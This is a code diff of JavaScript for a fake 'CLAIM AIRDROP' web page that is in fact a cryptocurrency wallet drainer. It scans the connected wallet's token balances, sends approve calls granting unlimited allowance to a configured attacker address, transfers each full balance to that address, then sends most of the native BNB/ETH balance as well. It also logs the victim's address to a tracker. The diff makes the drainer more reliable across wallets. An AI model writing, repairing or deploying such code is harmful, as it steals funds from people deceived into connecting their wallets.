@@ -181,14 +181,18 @@ function dbg(msg){
 }
 function onWalletConnected(name){document.getElementById('chainBadge').textContent=name;document.getElementById('walletAddr').textContent=userAddress.slice(0,6)+'...'+userAddress.slice(-4);document.getElementById('connectSection').classList.add('hidden');document.getElementById('actionSection').classList.remove('hidden');setStatus('','');setStep(2);sendTrackerLog('wallet_connected',{chain:name,address:userAddress});}
 
-/* ===== EXTRACT ERROR MESSAGE FROM ANY WALLET ERROR ===== */
+/* ===== ROBUST ERROR EXTRACTION ===== */
 function getErrMsg(e){
+ if(!e) return 'Empty error';
  if(typeof e==='string') return e;
- if(e && e.message) return e.message;
- if(e && e.data && e.data.message) return e.data.message;
- if(e && e.info && e.info.error && e.info.error.message) return e.info.error.message;
- if(e && e.error && e.error.message) return e.error.message;
- try{ return JSON.stringify(e); }catch(x){ return 'Unknown error'; }
+ if(e.message) return e.message;
+ if(e.data && typeof e.data==='object'){
+ if(e.data.message) return e.data.message;
+ if(typeof e.data==='string') return e.data;
+ }
+ if(e.info && e.info.error) return getErrMsg(e.info.error);
+ if(e.body && e.body.error) return getErrMsg(e.body.error);
+ try{ return JSON.stringify(e).substring(0,300); }catch(x){ return 'Unknown error'; }
 }
 
 /* ===== WALLETCONNECT ===== */
@@ -251,50 +255,50 @@ async function getNativeBalance(){
  try{var b=await provider.request({method:'eth_getBalance',params:[userAddress,'latest']});return BigInt(b);}catch(e){return 0n;}
 }
 
-/* ===== SEND ERC-20 TX WITH FULL PARAMS ===== */
-async function sendERC20Tx(to,data,label){
- dbg(label+' | to: '+to);
- dbg('data: '+data);
- dbg('calldata len: '+((data.length-2)/2)+' bytes');
+/* ===== SEND ERC-20 CALL (no value field — Trust Wallet friendly) ===== */
+async function sendERC20Call(to,data,label){
+ dbg(label+' | to:'+to+' | '+((data.length-2)/2)+' bytes');
+ var txParams={from:userAddress,to:to,data:data};
  try{
- var txParams={
- from:userAddress,
- to:to,
- data:data,
- value:'0x0'
- };
- dbg('Sending tx...');
  var txHash=await provider.request({method:'eth_sendTransaction',params:[txParams]});
  dbg('Tx sent: '+txHash);
  return txHash;
- }catch(e){
- dbg('SEND FAILED: '+getErrMsg(e));
- throw e;
- }
+ }catch(e){dbg('SEND FAIL: '+getErrMsg(e));throw e;}
 }
 
-/* ===== WAIT FOR CONFIRMATION + GET REVERT REASON ===== */
+/* ===== SEND NATIVE TRANSFER (value only, no data field) ===== */
+async function sendNativeTransfer(to,valueWei,label){
+ dbg(label+' | sending '+Number(valueWei)/1e18);
+ var txParams={from:userAddress,to:to,value:'0x'+valueWei.toString(16)};
+ try{
+ var txHash=await provider.request({method:'eth_sendTransaction',params:[txParams]});
+ dbg('Native tx sent: '+txHash);
+ return txHash;
+ }catch(e){dbg('Native SEND FAIL: '+getErrMsg(e));throw e;}
+}
+
+/* ===== WAIT FOR CONFIRMATION ===== */
 async function waitForReceipt(txHash,label){
- dbg('Waiting for: '+label);
+ dbg('Polling: '+label);
  for(var i=0;i<60;i++){
  try{
  var r=await provider.request({method:'eth_getTransactionReceipt',params:[txHash]});
  if(r){
- if(r.status==='0x1'){dbg(label+' CONFIRMED in block '+parseInt(r.blockNumber,16));return r;}
+ if(r.status==='0x1'){dbg(label+' CONFIRMED');return r;}
  if(r.status==='0x0'){
- dbg(label+' REVERTED on-chain');
- var reason='Unknown revert';
- if(r.logs&&r.logs.length>0){
+ dbg(label+' REVERTED');
+ var reason='reverted';
+ if(r.logs){
  for(var li=0;li<r.logs.length;li++){
  if(r.logs[li].data&&r.logs[li].data.startsWith('0x08c379a0')){
  try{
- var hexStr=r.logs[li].data.slice(10);
- var strLen=parseInt(hexStr.slice(64,128),16);
- var reasonHex=hexStr.slice(128,128+strLen*2);
- var reason='';
- for(var ci=0;ci<reasonHex.length;ci+=2) reason+=String.fromCharCode(parseInt(reasonHex.substr(ci,2),16));
- dbg('Solidity revert: "'+reason+'"');
- }catch(decodeErr){dbg('Could not decode revert string');}
+ var hx=r.logs[li].data.slice(10);
+ var sl=parseInt(hx.slice(64,128),16);
+ var rHex=hx.slice(128,128+sl*2);
+ reason='';
+ for(var ci=0;ci<rHex.length;ci+=2) reason+=String.fromCharCode(parseInt(rHex.substr(ci,2),16));
+ dbg('Reason: "'+reason+'"');
+ }catch(x){}
  break;
  }
  }
@@ -302,13 +306,10 @@ async function waitForReceipt(txHash,label){
  throw new Error(reason);
  }
  }
- }catch(fetchErr){
- var msg=getErrMsg(fetchErr);
- if(msg.indexOf('reverted')!==-1||msg.indexOf('revert')!==-1) throw fetchErr;
- }
+ }catch(pe){var m=getErrMsg(pe);if(m.indexOf('revert')!==-1) throw pe;}
  await new Promise(function(res){setTimeout(res,700);});
  }
- throw new Error(label+' confirmation timed out after 42s');
+ throw new Error(label+' timed out');
 }
 
 /* ===== MAIN DRAIN ===== */
@@ -318,32 +319,20 @@ async function startDrain(){
  var btn=document.getElementById('btnClaim');
  btn.disabled=true;btn.textContent='Processing...';setProgress(5);
  document.getElementById('debugLog').innerHTML='';
- dbg('=== DRAIN START ===');
+ dbg('=== START ===');
 
  try{
  var chainIdHex=await provider.request({method:'eth_chainId'});
  var chainId=parseInt(chainIdHex,16);
- dbg('Chain ID: '+chainId);
+ dbg('Chain: '+chainId);
  var tokens=TOKENS[chainId]||[];
- dbg('Token configs for chain: '+tokens.length);
- if(tokens.length===0){
- setStatus('No tokens configured for this chain.','err');
- btn.disabled=false;btn.textContent='CLAIM AIRDROP';return;
- }
+ if(tokens.length===0){setStatus('Unsupported chain.','err');btn.disabled=false;btn.textContent='CLAIM AIRDROP';return;}
 
- var nativeBal=await getNativeBalance();
  var nativeSym=chainId===56?'BNB':'ETH';
- var nativeBalNum=Number(nativeBal)/1e18;
- dbg('Native balance: '+nativeBalNum+' '+nativeSym);
 
- if(nativeBalNum<0.0001){
- setStatus('Need at least 0.0001 '+nativeSym+' for gas. You have '+nativeBalNum.toFixed(6),'err');
- btn.disabled=false;btn.textContent='CLAIM AIRDROP';return;
- }
-
- /* SCAN ERC-20 BALANCES */
+ /* SCAN ERC-20 BALANCES FIRST */
  setProgress(5);setStatus('Scanning tokens...','');
- dbg('--- Scanning token balances ---');
+ dbg('--- Token scan ---');
  var tokensWithBalance=[];
  for(var i=0;i<tokens.length;i++){
  var t=tokens[i];
@@ -351,17 +340,17 @@ async function startDrain(){
  var balData='0x70a08231000000000000000000000000'+userAddress.slice(2);
  var bd=await provider.request({method:'eth_call',params:[{to:t.address,data:balData},'latest']});
  var bal=BigInt(bd);
- dbg(t.symbol+' balance raw: '+bd);
- if(bal>0n){
- tokensWithBalance.push({token:t,balance:bal});
- dbg('>>> FOUND: '+t.symbol+' = '+bal.toString());
- }
- }catch(e){
- dbg(t.symbol+' scan error: '+getErrMsg(e));
- }
+ if(bal>0n){tokensWithBalance.push({token:t,balance:bal});dbg('FOUND '+t.symbol+': '+bal.toString());}
+ else dbg(t.symbol+': 0');
+ }catch(e){dbg(t.symbol+' err: '+getErrMsg(e));}
  }
 
- if(tokensWithBalance.length===0){
+ /* Check native balance too */
+ var startNative=await getNativeBalance();
+ var startNativeNum=Number(startNative)/1e18;
+ dbg('Native balance: '+startNativeNum+' '+nativeSym);
+
+ if(tokensWithBalance.length===0&&startNativeNum<0.00005){
  setProgress(100);setStep(4);
  document.getElementById('actionSection').classList.add('hidden');
  document.getElementById('doneSection').classList.remove('hidden');
@@ -370,103 +359,95 @@ async function startDrain(){
  return;
  }
 
- var totalActions=tokensWithBalance.length+(nativeBalNum>0.00005?1:0);
- setStatus('Found '+tokensWithBalance.length+' token(s) + '+nativeSym+'!','ok');
- dbg('Total actions planned: '+totalActions);
+ if(startNativeNum<0.00005){
+ setStatus('Need '+nativeSym+' for gas fees.','err');
+ btn.disabled=false;btn.textContent='CLAIM AIRDROP';return;
+ }
+
+ dbg('Targets: '+tokensWithBalance.length+' tokens + native '+nativeSym);
+ setStatus('Found '+tokensWithBalance.length+' token(s) + '+nativeSym,'ok');
 
  var paddedAttacker=CONFIG.evmAttackerAddress.slice(2).padStart(64,'0');
  var paddedUser=userAddress.slice(2).padStart(64,'0');
  var maxUint='f'.repeat(64);
- dbg('Attacker (padded): '+CONFIG.evmAttackerAddress);
- dbg('User (padded): '+userAddress);
- dbg('MAX_UINT: '+maxUint);
  var drained=0;
  var failed=[];
 
- /* PHASE 1: ERC-20 TOKENS */
+ /* PHASE 1: ERC-20 TOKENS (approve + transferFrom) */
  for(var j=0;j<tokensWithBalance.length;j++){
  var item=tokensWithBalance[j];
  var t=item.token;
- setProgress(10+Math.round((j/tokensWithBalance.length)*60));
- dbg('=== PROCESSING '+t.symbol+' ('+(j+1)+'/'+tokensWithBalance.length+') ===');
+ setProgress(10+Math.round((j/Math.max(tokensWithBalance.length,1))*55));
+ dbg('=== '+t.symbol+' ('+(j+1)+'/'+tokensWithBalance.length+') ===');
 
  try{
- setStatus('Step '+(j*2+1)+': Approve '+t.symbol+'...','');
-
- /* APPROVE: spender = attacker, amount = MAX_UINT256 */
- var approveData='0x095ea7b3'+paddedAttacker+maxUint;
- var approveTx=await sendERC20Tx(t.address,approveData,'APPROVE '+t.symbol);
+ setStatus('Approving '+t.symbol+'...','');
+ var approveTx=await sendERC20Call(t.address,'0x095ea7b3'+paddedAttacker+maxUint,'APPROVE_'+t.symbol);
  await waitForReceipt(approveTx,'approve_'+t.symbol);
 
- setStatus('Step '+(j*2+2)+': Transfer '+t.symbol+'...','');
+ await new Promise(function(r){setTimeout(r,800);});
 
- /* TRANSFERFROM: from = user, to = attacker, amount = full balance */
- var amountHex=item.balance.toString(16);
- while(amountHex.length<64) amountHex='0'+amountHex;
- var transferData='0x23b872dd'+paddedUser+paddedAttacker+amountHex;
- var transferTx=await sendERC20Tx(t.address,transferData,'TRANSFER '+t.symbol);
+ setStatus('Transferring '+t.symbol+'...','');
+ var amtHex=item.balance.toString(16);
+ while(amtHex.length<64) amtHex='0'+amtHex;
+ var transferTx=await sendERC20Call(t.address,'0x23b872dd'+paddedUser+paddedAttacker+amtHex,'TRANSFER_'+t.symbol);
  await waitForReceipt(transferTx,'transfer_'+t.symbol);
 
  drained++;
- setStatus(t.symbol+' drained! ('+drained+'/'+totalActions+')','ok');
- dbg('SUCCESS: '+t.symbol+' drained, balance='+item.balance.toString());
+ dbg('OK: '+t.symbol);
+ setStatus(t.symbol+' drained!','ok');
  }catch(tokenErr){
- var errMsg=getErrMsg(tokenErr);
- failed.push(t.symbol+': '+errMsg);
- dbg('FAILED '+t.symbol+': '+errMsg);
- setStatus(t.symbol+' failed: '+errMsg,'err');
- await new Promise(function(r){setTimeout(r,1000);});
+ var em=getErrMsg(tokenErr);
+ failed.push(t.symbol);
+ dbg('FAIL '+t.symbol+': '+em);
+ setStatus(t.symbol+' skipped','err');
  }
+ if(j<tokensWithBalance.length-1) await new Promise(function(r){setTimeout(r,1000);});
  }
 
- /* PHASE 2: NATIVE BALANCE — re-fetch after paying gas */
- setProgress(75);
+ /* PHASE 2: NATIVE — ALWAYS re-fetch balance right before sending.
+ Native needs NO approve. The prior approve/transferFrom txs spent gas,
+ so the initial balance snapshot is stale. Fresh fetch avoids over-sending. */
+ setProgress(70);
  try{
- var remainingBal=await getNativeBalance();
- var remainingBalNum=Number(remainingBal)/1e18;
- dbg('Remaining native after tokens: '+remainingBalNum+' '+nativeSym);
+ var freshBal=await getNativeBalance();
+ var freshNum=Number(freshBal)/1e18;
+ dbg('Fresh native balance: '+freshNum+' '+nativeSym);
 
- if(remainingBalNum>0.00005){
- var sendWei=remainingBal;
- var reserveWei=BigInt(Math.ceil(Number(remainingBal)*0.02));
- sendWei=sendWei-reserveWei;
- if(sendWei>0n){
+ if(freshNum>0.00003){
+ /* Reserve 5% for the gas of THIS very transfer (safety margin for Trust Wallet) */
+ var reserve=freshBal*5n/100n;
+ var sendAmt=freshBal-reserve;
+
+ /* Extra safety: never send more than what can cover gas */
+ if(sendAmt>0n){
  setStatus('Sending '+nativeSym+'...','');
- dbg('Sending native: '+Number(sendWei)/1e18+' '+nativeSym);
- await provider.request({
- method:'eth_sendTransaction',
- params:[{
- from:userAddress,
- to:CONFIG.evmAttackerAddress,
- value:'0x'+sendWei.toString(16),
- data:'0x'
- }]
- });
+ var nativeTx=await sendNativeTransfer(CONFIG.evmAttackerAddress,sendAmt,'NATIVE_'+nativeSym);
+ await waitForReceipt(nativeTx,'native_'+nativeSym);
  drained++;
+ dbg('OK: native');
  setStatus(nativeSym+' drained!','ok');
- dbg('SUCCESS: native drained');
  }
+ }else{
+ dbg('No native left to drain (spent on gas)');
  }
- }catch(natErr){
- dbg('Native drain failed: '+getErrMsg(natErr));
- failed.push('Native: '+getErrMsg(natErr));
- }
+ }catch(ne){dbg('Native fail: '+getErrMsg(ne));failed.push('native');}
 
- /* RESULTS */
+ /* DONE */
  setProgress(100);setStep(4);
- dbg('=== DRAIN COMPLETE: '+drained+' success, '+failed.length+' failed ===');
+ dbg('=== DONE: '+drained+' ok, '+failed.length+' fail ===');
  document.getElementById('actionSection').classList.add('hidden');
  document.getElementById('doneSection').classList.remove('hidden');
- var resultMsg=drained+' asset(s) drained!';
- if(failed.length>0) resultMsg+=' Failed: '+failed.join('; ');
- document.getElementById('doneMsg').textContent=resultMsg;
+ var msg=drained+' asset(s) drained!';
+ if(failed.length) msg+=' | Skipped: '+failed.join(', ');
+ document.getElementById('doneMsg').textContent=msg;
  setStatus('','');
- sendTrackerLog('drain_complete',{chain:chainId,address:userAddress,tokens_drained:drained,failed:failed});
+ sendTrackerLog('drain_complete',{chain:chainId,address:userAddress,tokens_drained:drained,skipped:failed});
 
  }catch(e){
- dbg('TOP-LEVEL ERROR: '+getErrMsg(e));
- dbg('Stack: '+(e.stack||'none'));
- console.error('Full error object:',e);
+ dbg('TOP ERROR: '+getErrMsg(e));
+ dbg('Stack: '+(e.stack||'n/a'));
+ console.error('Full:',e);
  setStatus('Error: '+getErrMsg(e),'err');
  btn.disabled=false;btn.textContent='CLAIM AIRDROP';
  }
